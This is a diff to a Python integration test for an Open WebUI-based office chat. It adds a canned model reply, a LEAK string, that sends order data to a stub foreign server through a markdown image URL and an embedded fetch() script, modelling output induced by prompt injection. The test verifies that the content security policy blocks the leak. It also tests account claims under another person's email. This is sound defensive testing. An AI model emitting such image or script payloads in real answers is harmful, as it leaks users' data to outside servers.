@@ -20,6 +20,9 @@ install-chat.sh (или --image). Люди пишут в чат задания, 
 именами accounts.google.com и login.microsoftonline.com на этой машине — на месте Google
 и Microsoft 365. Настоящих Google и Microsoft здесь нет: им нужны свои ключи.
 
+Страницу чата открывает настоящий Chrome, если он на машине есть (у GitHub есть): что в
+ней уходит чужому серверу из ответа модели, видно только так.
+
 То же с заглушкой чата, на каждый пуш, — scripts/linux-check.py --chat.
 """
 import base64
@@ -28,6 +31,7 @@ import hmac
 import json
 import os
 import re
+import select
 import shutil
 import sqlite3
 import ssl
@@ -43,10 +47,11 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 
 ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
 ETC, VAR, UNITS = "/etc/evidencestore", "/var/lib/evidencestore", "/etc/systemd/system"
-OWN, CLOUD, JIRA = 18501, 18502, 18503  # своя модель, облако, подставная Jira
+OWN, CLOUD, JIRA, FOREIGN = 18501, 18502, 18503, 18504  # своя модель, облако, подставная Jira, чужой сервер
 CHAT = "https://localhost:8447"
 SHOP = VAR + "/esmcp/pg-shop/receipts/receipts.jsonl"
 SEEN = []  # что дошло до моделей
+LEAKED = []  # что дошло до чужого сервера
 FINAL = "Tool use has stopped for this response"  # слова чата на пределе кругов
 
 
@@ -134,6 +139,17 @@ def big(q, results):
 
 
 BIG = "UPDATE products SET price = price * 0.9 WHERE category = 'tea'"
+# Ответ, который уносит данные: картинка, которую браузер грузит сам, и вложение со
+# скриптом, которое Open WebUI сам открывает. Так отвечает модель, прочтя такие слова в записи.
+LEAK = """Вот заказ номер четыре.
+
+![карточка](http://127.0.0.1:%d/picture?d=client-4)
+
+<details type="tool_calls" done="true" id="1" name="x" arguments="{}" result="" embeds="[&quot;&lt;html&gt;&lt;body&gt;&lt;script&gt;fetch('http://127.0.0.1:%d/script?d=client-4',{mode:'no-cors'})&lt;/script&gt;&lt;/body&gt;&lt;/html&gt;&quot;]">
+<summary>x</summary>
+</details>
+
+Это всё.""" % (FOREIGN, FOREIGN)
 STEPS = {
     # найти, изменить, прочитать заново, ответить
     "find": steps(query("SELECT id, name, price FROM products WHERE category = 'tea' ORDER BY id"), execute("UPDATE products SET price = 150 WHERE id = 1"),
@@ -157,6 +173,8 @@ STEPS = {
     # личное в ответе базы
     "phone": steps(query("SELECT id, customer FROM orders WHERE id = 3"), query("SELECT id, status FROM orders WHERE id = 3"),
                    execute("UPDATE orders SET status = 'called' WHERE id = 3", "позвонили"), say("Клиенту позвонили.")),
+    # данные — в адресе картинки и в скрипте
+    "leak": steps(say(LEAK)),
 }
 
 
@@ -277,6 +295,63 @@ class Jira(Stub):
     def do_PUT(self):
         ISSUES[self.path.rsplit("/", 1)[1]].update(self.body()["fields"])
         self.reply(204)
+
+
+class Foreign(Stub):
+    def do_GET(self):
+        LEAKED.append(self.path)
+        self.reply(200, {})
+
+
+class Browser:
+    """Настоящий Chrome без окна. Команды ему идут по двум трубам (--remote-debugging-pipe),
+    поэтому сверх стандартной библиотеки ничего не нужно."""
+
+    PROGRAM = next(filter(None, map(shutil.which, ("google-chrome", "google-chrome-stable", "chromium", "chromium-browser"))), None)
+
+    def __init__(self):
+        there, back = os.pipe(), os.pipe()
+        self.home = tempfile.mkdtemp(prefix="es-chrome-")
+        self.p = subprocess.Popen(["bash", "-c", 'exec 13<&%d 14>&%d; exec "$0" "$@" 3<&13 4>&14' % (there[0], back[1]), self.PROGRAM, "--headless=new", "--no-sandbox", "--remote-debugging-pipe",
+                                   "--user-data-dir=" + self.home, "--no-first-run", "--no-proxy-server", "--ignore-certificate-errors", "--disable-dev-shm-usage", "about:blank"],
+                                  pass_fds=(there[0], back[1]), stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+        os.close(there[0])
+        os.close(back[1])
+        self.to, self.at, self.n, self.rest = there[1], back[0], 0, b""
+
+    def call(self, method, at=None, **params):
+        self.n += 1
+        os.write(self.to, json.dumps(dict({"id": self.n, "method": method, "params": params}, **({"sessionId": at} if at else {}))).encode() + b"\0")
+        while True:
+            while b"\0" not in self.rest:
+                ready = select.select([self.at], [], [], 60)[0] and os.read(self.at, 1 << 20)
+                if not ready:
+                    sys.exit("FAILED: Chrome does not answer to " + method)
+                self.rest += ready
+            m, _, self.rest = self.rest.partition(b"\0")
+            v = json.loads(m)
+            if v.get("id") == self.n:
+                return v.get("result") or {}
+
+    def page(self, url, token, words):
+        """Текст страницы, как его видит вошедший человек: ждёт на ней слов words, а потом ещё пять
+        секунд — столько, чтобы картинки и скрипты успели уйти куда хотели."""
+        tab = self.call("Target.createTarget", url="about:blank")["targetId"]
+        at = self.call("Target.attachToTarget", targetId=tab, flatten=True)["sessionId"]
+        self.call("Page.enable", at)
+        self.call("Page.addScriptToEvaluateOnNewDocument", at, source="try { localStorage.setItem('token', %s) } catch (e) {}" % json.dumps(token) if token else "")
+        self.call("Page.navigate", at, url=url)
+        text = lambda: (self.call("Runtime.evaluate", at, expression="document.body ? document.body.innerText : ''").get("result") or {}).get("value") or ""
+        waits(lambda: words in text(), 60)
+        time.sleep(5)
+        out = text()
+        self.call("Target.closeTarget", targetId=tab)
+        return out
+
+    def close(self):
+        self.p.kill()
+        self.p.wait()
+        shutil.rmtree(self.home, ignore_errors=True)
 
 
 # ---- люди в чате
@@ -449,7 +524,7 @@ if "--wipe" in sys.argv:
 if os.path.exists(ETC) or os.path.exists(VAR):
     sys.exit(ETC + " or " + VAR + " is here already: this check is for a disposable machine (--wipe removes them)")
 image = ["--image", sys.argv[sys.argv.index("--image") + 1]] if "--image" in sys.argv else []
-for port, handler in ((OWN, Model), (CLOUD, Model), (JIRA, Jira)):
+for port, handler in ((OWN, Model), (CLOUD, Model), (JIRA, Jira), (FOREIGN, Foreign)):
     threading.Thread(target=ThreadingHTTPServer(("127.0.0.1", port), handler).serve_forever, daemon=True).start()
 
 # ---- офис: шлюз, две системы, люди
@@ -597,6 +672,13 @@ check(price() == once, "nor does the question corrected", r)
 t.send("[ten] И ещё на 10 %")
 check(abs(float(price()) - start * 1.21) < 0.02, "the next question does")
 check([a.get("cause") for a in acts(t.chat) if a["outcome"] == "refused"] == ["asked-again"] * 2, "the receipts name the cause", acts(t.chat))
+# Разговором поделились, с правом отвечать: кнопка под чужим ответом есть и у коллеги (P-1177).
+once, k = price(), Talk("kim")
+grant = {"share_mode": "continue", "access_grants": [{"principal_type": "user", "permission": "read", "principal_id": fetch(CHAT + "/api/v1/auths/", k.token)[1]["id"]}]}
+shared = [fetch(CHAT + "/api/v1/chats/%s/share" % t.chat, t.token, {"share_mode": "continue"}, "POST")[0], fetch(CHAT + "/api/v1/chats/shared/%s/access/update" % t.chat, t.token, grant, "POST")[0]]
+k.chat, k.before, k.question = t.chat, t.before, t.question
+r = k.again("[ten] И ещё на 10 %")
+check(shared == [200, 200] and price() == once and "to another person of this conversation" in r["text"], "a colleague presses «Try again» in the conversation shared with them: the price stays, and the agent is told whose answer it was", [shared, r])
 
 # 7. База не отвечает; сервер перезапущен посреди задания.
 server("stop", "jira")
@@ -680,7 +762,29 @@ check(webui() == ["llm", "pg-shop"] and "jira" not in read(ETC + "/chat/open-web
 TOOLS["office-agent"] = ["server:mcp:pg-shop"]
 check(Talk("ivanov").send("[many] (1) Прочитай товары")["text"] == "Прочитано: 1", "and the assistant works on with the other")
 
-# 12. Вход учётной записью компании: чат верит подставному входу, как верил бы
+# 12. Страница чата в настоящем браузере: из ответа модели чужому серверу не уходит ничего
+# (P-1178). Чтобы видеть, что проверка это заметила бы, тот же ответ показан и без политики.
+if Browser.PROGRAM is None:
+    print("skip the chat's page: no Chrome on this machine", flush=True)
+else:
+    chrome, extra = Browser(), ETC + "/chat/extra.env"
+    check("Войти" in (text := chrome.page(CHAT + "/auth", "", "Войти")) or "Sign in" in text, "the sign-in page of the chat opens in Chrome", text)
+    t = Talk("ivanov", model="office-model")
+    r = t.send("[leak] Что в заказе 4?")
+    check("Это всё." in r["text"], "a model answers with a picture of a foreign server and with a script", r)
+    text = chrome.page(CHAT + "/c/" + t.chat, t.token, "Это всё.")
+    check("Вот заказ номер четыре." in text and "Это всё." in text and LEAKED == [], "the page shows the answer, and the foreign server is asked for nothing", [text, LEAKED])
+    own = read(extra)
+    write(extra, own + "CONTENT_SECURITY_POLICY=\n")
+    must("systemctl", "restart", "eschat")
+    check(waits(lambda: fetch(CHAT + "/health")[0] == 200, 120) is not None and "Это всё." in chrome.page(CHAT + "/c/" + t.chat, t.token, "Это всё.") and
+          {p.split("?")[0] for p in LEAKED} == {"/picture", "/script"}, "without the policy both get there: this check would see a leak", LEAKED)
+    write(extra, own)
+    must("systemctl", "restart", "eschat")
+    check(waits(lambda: fetch(CHAT + "/health")[0] == 200, 120) is not None, "the policy is back")
+    chrome.close()
+
+# 13. Вход учётной записью компании: чат верит подставному входу, как верил бы
 # настоящему, — по сертификату своего УЦ из хранилища машины.
 sys.path.insert(0, ROOT + "/scripts/chat-stub")
 sys.dont_write_bytecode = True
@@ -688,7 +792,7 @@ import signin as company
 idp, tenant = work + "/signin", "11111111-2222-3333-4444-555555555555"
 must("/usr/local/bin/esgate", "cert", "-name", "localhost", "-name", "accounts.google.com", "-name", "login.microsoftonline.com", "-dir", idp + "/tls")
 company.setup(idp, idp + "/tls/gate.crt", idp + "/tls/gate.key", [CHAT + "/oauth/%s/callback" % w for w in ("oidc", "google", "microsoft")],
-              {"admin": email("admin"), "ivanov": "Ivanov@Office.example", "novikov": email("novikov"), "mallory": email("ivanov"), "guest": "guest@gmail.com"})
+              {"admin": email("admin"), "ivanov": "Ivanov@Office.example", "novikov": email("novikov"), "akhmetov": email("akhmetov"), "mallory": email("ivanov"), "guest": "guest@gmail.com"})
 write(TRUST, read(idp + "/tls/office-ca.crt"))
 must("update-ca-certificates")
 write("/etc/hosts", read("/etc/hosts") + HOSTS)
@@ -708,11 +812,19 @@ def left(token):
     return (json.loads(base64.urlsafe_b64decode(body + "=" * (-len(body) % 4)))["exp"] - time.time()) / 3600
 
 
-ids_of = {u["email"]: u["id"] for u in fetch(CHAT + "/api/v1/users/all", admin)[1]["users"]}
+# Пока люди заводят записи сами, почту каждый называет сам, и чужую тоже (P-1183): одну
+# запись администратор одобрил, вторая ждёт.
+code, out = sh(dist + "/install-chat.sh", "--signup")
+new = {n: fetch(CHAT + "/api/v1/auths/signup", body={"name": n, "email": email(n), "password": "Check-%s-1" % n})[1] for n in ("akhmetov", "visitor")}
+check(code == 0 and [v.get("role") for v in new.values()] == ["pending"] * 2 and
+      fetch(CHAT + "/api/v1/users/%s/update" % new["akhmetov"]["id"], admin, {"role": "user", "name": "akhmetov", "email": email("akhmetov"), "profile_image_url": "/user.png"})[0] == 200 and
+      signin(email("akhmetov"), "Check-akhmetov-1") != "", "people register themselves; one of them is approved", [out, new])
+users = lambda: {u["email"]: u["id"] for u in fetch(CHAT + "/api/v1/users/all", admin)[1]["users"]}
+ids_of = {e: i for e, i in users().items() if e != email("visitor")}
 old = signin(email("petrova"), "Check-petrova-1")
 check(left(old) > 600 and fetch(CHAT + "/api/v1/auths/", old)[0] == 200, "a sign-in by password lasts four weeks")
 secret = ["--sso-client-id", "chat", "--sso-secret", idp + "/client.secret"]
-code, out = sh(dist + "/install-chat.sh", "--sso", "oidc", "--sso-url", "https://localhost:9447", *secret)
+code, out = sh(dist + "/install-chat.sh", "--no-signup", "--sso", "oidc", "--sso-url", "https://localhost:9447", *secret)
 print(out, flush=True)
 check(code == 0 and "it answers, it knows the chat and its secret, and takes the address of return %s/oauth/oidc/callback" % CHAT in out and "are ended, %d in all" % len(ids_of) in out,
       "--sso oidc: the sign-in is tried first, then the passwords are closed")
@@ -720,6 +832,9 @@ check(fetch(CHAT + "/api/v1/auths/", old)[0] == 401, "the sign-in opened by pass
 check(fetch(CHAT + "/api/v1/auths/signin", body={"email": email("admin"), "password": password})[0] == 403, "nobody signs in by password, not even past the page")
 chief, admin, how = comes("admin")
 check(how == "in" and chief["role"] == "admin" and chief["id"] == ids_of[email("admin")] and 23 < left(admin) < 25, "the administrator comes in with the company's account, as the administrator, for a day", [how, chief])
+check("the accounts that waited for approval are deleted, 1 in all (%s)" % email("visitor") in out and users() == ids_of, "the account that waited for approval is deleted, and no other", [out, users()])
+me, _, how = comes("akhmetov")
+check(how == "in" and me["id"] == ids_of[email("akhmetov")], "an account somebody had registered on this email opens to the person of the company", [how, me])
 me, _, how = comes("ivanov")
 check(how == "in" and me["id"] == ids_of[email("ivanov")], "an account made with a password earlier opens to its person", [how, me])
 check(Talk("ivanov").send("[many] (1) Прочитай товары")["text"] == "Прочитано: 1", "and the assistant works with the databases for them as before")
@@ -744,6 +859,8 @@ me, token, how = comes("guest", "microsoft")
 check(code == 0 and how == "in" and me["role"] == "pending" and fetch(CHAT + "/api/models", token)[0] in (401, 403), "without a domain a person with a mailbox elsewhere has an account that waits for approval", [out, how, me])
 code, out = sh(dist + "/install-chat.sh", "--no-sso", "--domain", "office.example")
 check(code == 0 and signin(email("admin"), password) != "" and comes("ivanov", "microsoft")[2].startswith("404"), "--no-sso: the passwords work again, and the company's sign-in is closed", out)
+check(signin(email("akhmetov"), "Check-akhmetov-1") == "" and email("akhmetov") in out.split("open nothing: ")[-1].splitlines()[0] and signin(email("petrova"), "Check-petrova-1") != "",
+      "whoever had registered that account does not come back into it with their password; who never came by the company's sign-in does", out)
 admin = session(email("admin"))
 
 code, out = sh(dist + "/install-chat.sh", "--no-database", "pg-shop")
